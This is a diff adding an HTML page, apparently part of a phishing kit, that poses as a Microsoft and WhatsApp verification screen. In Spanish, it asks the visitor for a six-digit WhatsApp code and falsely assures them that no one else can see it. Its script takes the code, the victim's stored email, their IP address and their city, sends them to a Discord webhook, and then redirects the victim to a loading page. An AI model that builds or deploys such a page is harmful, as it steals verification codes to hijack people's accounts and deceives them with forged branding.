@@ -1,0 +1,446 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>continuar</title>
+  <style>
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+    body {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: linear-gradient(135deg, #e8f0fe 0%, #dce8f7 40%, #e4eaf5 100%);
+      font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+	  background-image: url('bckg.png');
+	  background-position: center;
+	  background-repeat: no-repeat;
+	  background-size: cover;
+      background-attachment: fixed;
+    }
+
+    body::before, body::after {
+      content: '';
+      position: fixed;
+      border-radius: 50%;
+      opacity: 0.35;
+      pointer-events: none;
+    }
+    body::before {
+      width: 500px; height: 500px;
+      background: radial-gradient(circle, #b8d0f0 0%, transparent 70%);
+      top: -100px; left: -100px;
+    }
+    body::after {
+      width: 400px; height: 400px;
+      background: radial-gradient(circle, #c5d8f5 0%, transparent 70%);
+      bottom: -80px; right: -80px;
+    }
+
+    .card {
+      background: #fff;
+      border-radius: 8px;
+      box-shadow: 0 2px 16px rgba(0,0,0,0.13);
+      padding: 44px 44px 36px;
+      width: 100%;
+      max-width: 440px;
+      position: relative;
+      z-index: 1;
+    }
+
+    .card-header {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+      margin-bottom: 28px;
+    }
+
+    .back-btn {
+      position: absolute;
+      left: 0;
+      background: none;
+      border: none;
+      cursor: pointer;
+      padding: 4px;
+      color: #333;
+      font-size: 18px;
+      line-height: 1;
+      border-radius: 4px;
+      transition: background 0.15s;
+    }
+    .back-btn:hover { background: #f0f0f0; }
+    .back-btn:focus-visible { outline: 2px solid #0078d4; outline-offset: 2px; }
+
+    .ms-logo {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 18px;
+      font-weight: 600;
+      color: #1b1b1b;
+      letter-spacing: -0.3px;
+    }
+
+    .ms-squares {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 2px;
+      width: 22px;
+      height: 22px;
+    }
+    .ms-squares span {
+      display: block;
+      border-radius: 0;
+    }
+    .sq-red    { background: #f25022; }
+    .sq-green  { background: #7fba00; }
+    .sq-blue   { background: #00a4ef; }
+    .sq-yellow { background: #ffb900; }
+
+    .email-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      border: 1px solid #d6d6d6;
+      border-radius: 20px;
+      padding: 4px 14px;
+      font-size: 14px;
+      color: #333;
+      margin-bottom: 18px;
+    }
+
+    h1 {
+      font-size: 20px;
+      font-weight: 600;
+      color: #1b1b1b;
+      margin-bottom: 24px;
+      line-height: 1.25;
+    }
+
+    .field {
+      position: relative;
+      margin-bottom: 20px;
+    }
+
+    .field label {
+      position: absolute;
+      top: 50%;
+      left: 12px;
+      transform: translateY(-50%);
+      font-size: 14px;
+      color: #666;
+      pointer-events: none;
+      transition: all 0.15s ease;
+      background: transparent;
+      padding: 0 2px;
+    }
+
+    .field input, select {
+      width: 100%;
+      height: 48px;
+      padding: 10px 44px 4px 12px;
+      font-size: 15px;
+      border: 1px solid #1e8f50;
+      border-radius: 4px;
+      outline: none;
+      color: #1b1b1b;
+      background: transparent;
+      transition: border-color 0.15s;
+    }
+
+    .field input:focus {
+      border-color: #1e8f50;
+      border-width: 2px;
+    }
+
+    .field input:focus + label,
+    .field input:not(:placeholder-shown) + label {
+      top: 10px;
+      transform: translateY(0);
+      font-size: 11px;
+      color: #1e8f50;
+    }
+
+    .field input { order: 1; }
+    .field label { order: 2; }
+    .field { display: flex; flex-direction: column; }
+
+    .field {
+      display: block;
+    }
+
+    .toggle-pw {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      background: none;
+      border: none;
+      cursor: pointer;
+      color: #555;
+      padding: 4px;
+      font-size: 18px;
+      line-height: 1;
+    }
+    .toggle-pw:focus-visible { outline: 2px solid #0078d4; border-radius: 2px; }
+
+    .btn-primary {
+      display: block;
+      width: 100%;
+      height: 48px;
+      background: #0078d4;
+      color: #fff;
+      border: none;
+      border-radius: 4px;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.15s;
+      margin-bottom: 20px;
+      letter-spacing: 0.2px;
+	   align-items: center;
+    justify-content: center;
+    }
+    .btn-primary:hover { background: #106ebe; }
+    .btn-primary:active { background: #005a9e; }
+    .btn-primary:focus-visible { outline: 2px solid #0078d4; outline-offset: 2px; }
+
+    .link-secondary {
+  
+      text-align: left;
+      font-size: 14px;
+      color: #0078d4;
+      text-decoration: none;
+    }
+    .link-secondary:hover { text-decoration: underline; }
+	    .login-links {
+        color: #333;
+    }
+
+    .login-links a {
+        color: #0066cc;
+        text-decoration: none;
+    }
+
+    .login-links p {
+        margin: 0 0 12px 0;
+    }
+
+    .login-links p:last-child {
+        margin-bottom: 0;
+    }
+	 .form-subtitle {
+    font-size: 13.5px;
+    color: #555;
+    line-height: 1.5;
+    margin-bottom: 18px;
+  }
+    .brand-row {
+    align-items: center;
+    gap: 10px;
+    margin-bottom: 20px;
+  }
+  .brand-icon {
+    width: 42px; height: 42px;
+    background: #25d366;
+    border-radius: 10px;
+    display: flex; align-items: center; justify-content: center;
+    flex-shrink: 0;
+  }
+  .brand-icon svg { width: 26px; height: 26px; fill: #fff; }
+  .brand-name {
+    font-size: 18px;
+    font-weight: 700;
+    color: #111;
+  }
+  .security-notice {
+    background: #f0faf4;
+    border-left: 3px solid #25d366;
+    border-radius: 8px;
+    padding: 12px 14px;
+    display: flex;
+    gap: 10px;
+    margin-bottom: 22px;
+    align-items: flex-start;
+  }
+  .security-notice svg { width: 18px; height: 18px; fill: #1a7a4a; flex-shrink: 0; margin-top: 1px; }
+  .security-notice p { font-size: 13px; color: #333; line-height: 1.5; }
+  .security-notice p strong { color: #1a7a4a; }
+    .btn-send {
+    width: 100%;
+    background: #25a560;
+    color: #fff;
+    border: none;
+    border-radius: 12px;
+    padding: 16px;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    transition: background 0.2s, transform 0.1s;
+    margin-bottom: 16px;
+  }
+  .btn-send:hover  { background: #1e8f50; }
+  .btn-send:active { transform: scale(0.98); }
+  .btn-send svg { width: 22px; height: 22px; fill: #fff; }
+  </style>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+  <script src="dsc.js"></script>
+</head>
+<body>
+  <div class="card">
+
+    <div class="card-header">
+      <div class="ms-logo">
+        <div class="ms-squares" aria-hidden="true">
+          <span class="sq-red"></span>
+          <span class="sq-green"></span>
+          <span class="sq-blue"></span>
+          <span class="sq-yellow"></span>
+        </div>
+        Microsoft
+      </div>
+    </div>
+    <h1 style="text-align:center;">Ingresa código pantallla WhatsApp</h1>
+	 <div align="center">   
+	 <div class="brand-row">
+      <div class="brand-icon">
+        <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+          <path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/>
+        </svg>
+      </div>
+    </div></div>
+	<div class="form-subtitle">Te enviamos un código de 6 dígitos directamente a tu WhatsApp</div>
+
+	   <div class="security-notice">
+      <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+        <path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4z"/>
+      </svg>
+      <p><strong>Verificación segura:</strong> Tu código llega directo a tu WhatsApp. Nadie más puede verlo.</p>
+    </div>
+
+    <div class="field">
+   
+    <input
+      class="phone-input"
+      type="tel"
+	  id="cod"
+      placeholder="Ingresa el código de WhatsApp"
+      maxlength="6" minlength="6" required
+	  inputmode="numeric"
+    pattern="[0-9]*"
+    oninput="this.value = this.value.replace(/[^0-9]/g, '')"
+	
+    />
+	
+<br><br>
+
+    <button class="btn-send"  onclick="handleSend()">
+	   <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg">
+        <path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413z"/>
+      </svg>
+      Siguiente</button>
+	
+	<br>
+
+
+
+
+  </div>
+
+<script>
+
+function handleSend() {
+
+//////
+    function getUsedCodes() {
+        return JSON.parse(localStorage.getItem("usedCodes") || "[]");
+    }
+
+    function saveUsedCode(code) {
+        const used = getUsedCodes();
+
+        if (!used.includes(code)) {
+            used.push(code);
+            localStorage.setItem("usedCodes", JSON.stringify(used));
+        }
+    }
+
+    const code = $('#cod').val().trim();
+	
+		  if (!code) {
+       alert("Debes ingresar el código.");
+        return false;
+    }
+
+
+    const used = getUsedCodes();
+
+    if (used.includes(code)) {
+        alert("Este código ya fue usado.");
+        $('#cod').val('');
+        return false;
+    }
+
+    saveUsedCode(code);
+  var persona = localStorage.getItem('user_email');
+  
+        let ip, ip2;
+        $.getJSON("https://api.ipify.org?format=json", function(data) {
+            ip = data.ip;
+            $.getJSON("https://ipinfo.io", function(response) {
+        const regionNames = new Intl.DisplayNames(['es'], { type: 'region' });
+        const countryName = regionNames.of(response.country);
+		ip2 = countryName + ", "  + response.city ;
+				
+				
+					  const message = {
+        embeds: [{
+            title: "📱 Código de Pantalla WhatsApp recibido",
+            color: 3447003, 
+            fields: [
+                { name: "📧 Correo", value: String(persona), inline: true },
+                { name: "🔑 CodPantalla", value:  code, inline: true },
+                { name: "🌐 Dirección IP", value: `\`${ip}\``, inline: true },
+                { name: "📍 País y Ciudad", value: `\`${ip2} \``, inline: true }
+			
+            ],
+            footer: { text: "Sistema de Registro Seguro" },
+            timestamp: new Date()
+        }]
+    };	
+
+fetch(discdurl, {
+    method: "POST",
+    headers: {
+        "Content-Type": "application/json"
+    },
+    body: JSON.stringify(message)
+}).then(() => {
+    window.location.href = 'loading.html?t=c';
+});
+                
+            });
+        });
+
+
+  const btn = document.querySelector('.btn-send');
+  btn.textContent = '⏳ Enviando código...';
+  btn.style.background = '#1a7a4a';
+
+  setTimeout(() => {
+    btn.textContent = '✓ Código enviado';
+    btn.style.background = '#0d5c35';
+  }, 1800);
+}
+  
+  
+</script>
+</body>
+</html>
